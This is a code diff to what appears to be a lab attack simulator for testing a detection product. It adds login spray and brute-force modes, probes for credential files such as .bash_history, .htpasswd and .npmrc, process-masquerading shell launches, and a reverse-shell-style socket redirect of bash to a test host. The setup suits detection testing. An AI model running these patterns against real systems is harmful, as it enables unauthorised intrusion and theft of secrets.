@@ -23,10 +23,10 @@ def guard(net=True):
             sys.exit("命名空間有預設路由，拒絕執行")
 
 
-def get(src, path, port=8080, timeout=1.5):
+def get(src, path, port=8080, timeout=1.5, ua="ashield-sim"):
     try:
         c = http.client.HTTPConnection(TARGET, port, timeout=timeout, source_address=(src, 0))
-        c.request("GET", path, headers={"User-Agent": "ashield-sim"})
+        c.request("GET", path, headers={"User-Agent": ua})
         s = c.getresponse().status; c.close()
         return s
     except OSError:
@@ -87,10 +87,15 @@ def main():
     ap.add_argument("--sources", type=int, default=5)
     ap.add_argument("--rounds", type=int, default=1)
     ap.add_argument("--spread", action="store_true")
+    ap.add_argument("--sync", action="store_true")
+    ap.add_argument("--tag", default="user")
     a = ap.parse_args()
     w = a.what
     guard(net=not w.startswith("host-"))
-    login = lambda src, u: get(src, f"/login?u={u}", 8081)
+    def login(src, u):
+        u = u.replace("user", a.tag, 1) if u.startswith("user") else u
+        r = get(src, f"/{'slogin' if a.sync else 'login'}?u={u}", 8081, 8 if a.sync else 1.5)
+        return None if r == 429 else r
     if w == "sink":
         s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1); s.bind(("0.0.0.0", 4444)); s.listen(50)
         keep = []
@@ -101,7 +106,16 @@ def main():
     elif w == "spray":
         r = run(a.n, lambda i: login(a.src, f"user{i}"), a.gap)
     elif w == "brute":
-        r = run(a.n, lambda i: login(a.src, "victim"), a.gap)
+        r = run(a.n, lambda i: login(a.src, a.tag + "-victim"), a.gap)
+    elif w == "focus":
+        r = run(a.n, lambda i: login(f"203.0.113.{100 + i}", "focus"), a.gap, 0)
+    elif w == "ua":
+        r = run(a.n, lambda i: get(a.src, "/app/x", ua="artex-readonly/1.0"), a.gap)
+    elif w == "placeholder":
+        r = run(a.n, lambda i: get(a.src, "/zzz-nonexistent-abc"), a.gap)
+    elif w == "sensitive":
+        ps = ["/dump.sql", "/.bash_history", "/.htpasswd", "/.npmrc"]
+        r = run(a.n, lambda i: get(a.src, ps[i % 4]), a.gap)
     elif w == "ssh-spray":
         r = run(a.n, lambda i: ssh(a.src, f"nouser{i}"), a.gap, 2)
     elif w == "ssh-brute":
@@ -126,7 +140,9 @@ def main():
     elif w == "scan":
         r = run(a.n, lambda i: connect(a.src, 20000 + i), a.gap)
     elif w == "dirscan":
-        r = run(a.n, lambda i: get(a.src, f"/missing-{i}"), a.gap)
+        # 字典取自 SecLists Discovery/Web-Content/common.txt（MIT）
+        words = open(os.path.join(os.path.dirname(os.path.abspath(__file__)), "wordlist.txt")).read().split()
+        r = run(a.n, lambda i: get(a.src, "/" + words[i % len(words)]), a.gap)
     elif w == "probe":
         r = run(a.n, lambda i: get(a.src, PROBES[i % len(PROBES)]), a.gap)
     elif w == "burst":
@@ -149,6 +165,21 @@ def main():
             subprocess.run(["setpriv", "--reuid=www-data", "--regid=www-data", "--clear-groups", "/bin/sh", "-c", "true"], cwd="/")
             time.sleep(a.gap)
         r = {"ran": a.n}
+    elif w == "host-child":
+        # 以 labuser2 身分執行一個名叫 gunicorn 的無害父程序，再由它啟動 shell
+        shutil.copy("/usr/bin/python3", "/srv/ashield-lab/gunicorn")
+        code = "import subprocess; subprocess.run(['/bin/bash','-c','sleep 300; true'])"
+        spawn(["/srv/ashield-lab/gunicorn", "-c", code], "labuser2")
+        r = {"started": True}
+    elif w == "host-stdio":
+        # 無害：只把 sleep 型的 bash 標準輸入輸出接到測試接收端，不執行任何收到的內容
+        code = ("import os,socket; s=socket.create_connection(('198.51.100.200',4444)); os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);"
+                "os.execv('/bin/bash',['bash','-c','sleep 300; true'])")
+        r = {"pid": spawn(["python3", "-c", code], "labuser3")}
+    elif w == "host-renamed":
+        shutil.copy("/usr/bin/python3", "/srv/ashield-lab/svc")
+        open("/srv/ashield-lab/frpc.toml", "w").write("import time; time.sleep(300)")
+        r = {"pid": spawn(["/srv/ashield-lab/svc", "/srv/ashield-lab/frpc.toml"])}
     elif w == "host-out":
         r = {"pid": spawn(["python3", "-c", "import socket,time; s=socket.create_connection(('198.51.100.200',4444),3); time.sleep(5)"], "www-data")}
     elif w == "host-tunnel":
